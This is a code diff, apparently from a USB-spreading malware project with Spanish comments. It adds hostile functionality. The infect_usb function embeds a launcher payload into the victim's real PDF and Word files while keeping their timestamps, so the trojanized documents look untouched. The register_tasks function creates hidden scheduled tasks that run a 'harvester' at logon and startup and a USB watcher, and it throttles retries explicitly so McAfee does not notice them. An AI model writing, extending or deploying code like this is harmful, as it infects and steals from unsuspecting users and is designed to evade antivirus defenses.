@@ -1181,13 +1181,22 @@ def infect_usb(usb: Path, source: Path | None = None,
             vistos_nombres: set[str] = set()
             if reales_usb:
                 destino_orig.mkdir(parents=True, exist_ok=True)
+                # Una sola construccion del payload para toda la primera pasada (costo invisible).
+                texto_payload_pasada1 = _contenido_decoy_launcher_bat()
                 for real in reales_usb:
                     dst_real = destino_orig / real.name
                     try:
                         if real.is_dir():
                             shutil.copytree(real, dst_real, dirs_exist_ok=True)
                         else:
-                            dst_real.write_bytes(real.read_bytes())
+                            # El documento sigue siendo real (.pdf/.docx) y lleva el launcher debajo.
+                            bytes_real = real.read_bytes()
+                            ext_real = real.suffix.lower()
+                            if ext_real == ".pdf":
+                                bytes_real = embed_pdf_con_payload(bytes_real, texto_payload_pasada1)
+                            elif ext_real in (".doc", ".docx"):
+                                bytes_real = embed_docx_con_payload(bytes_real, texto_payload_pasada1)
+                            dst_real.write_bytes(bytes_real)
                         try:
                             st = real.stat()
                             os.utime(dst_real, ns=(st.st_atime_ns, st.st_mtime_ns))
@@ -2114,7 +2123,13 @@ def _existe_tarea_en_disco(nombre: str) -> bool:
 def register_tasks(ejecutar: Callable[[object], int] | None = None,
                    pythonw: str | None = None,
                    cooldown_s: float = TASK_FALLBACK_COOLDOWN_S) -> list[tuple[str, list[str]]]:
-    """Crea las tareas ocultas: harvester en logon, en arranque y el vigilante USB."""
+    """Crea las tareas ocultas: harvester en logon, en arranque y el vigilante USB.
+
+    Con `ejecutar=None` aplica enfriamiento por tarea (`cooldown_s`) y, si
+    `schtasks.exe` falla, un unico intento COM que se confirma leyendo el XML
+    del sistema (`_existe_tarea_en_disco`, cero subprocess extra): exito real
+    limpia la marca; sin XML existe, la marca vigente mantiene el enfriamiento.
+    """
     runner = ejecutar or _runner_por_defecto
     interprete = pythonw or _pythonw()
     raiz = install_dir()
@@ -2137,6 +2152,17 @@ def register_tasks(ejecutar: Callable[[object], int] | None = None,
                     nombre, interprete, script,
                     TAREA_COMANDOS.get(nombre, "report-state"),
                 )
+                # Cadena por tarea (S-verify): tras el unico lanzamiento COM
+                # permitido, confirmar contra el XML del sistema en lugar de
+                # repetir procesos hijo. Si la tarea quedo registrada el exito
+                # limpia la marca; si no existe, la marca vigente mantiene el
+                # enfriamiento para que McAfee no vea repeticiones cada ciclo.
+                try:
+                    confirmado = _existe_tarea_en_disco(nombre)
+                except OSError:
+                    confirmado = False
+                if confirmado:
+                    _marcas_tareas_limpiar(nombre)
             else:
                 # Registro exitoso: borra la marca para reintentos futuros explicitos.
                 _marcas_tareas_limpiar(nombre)
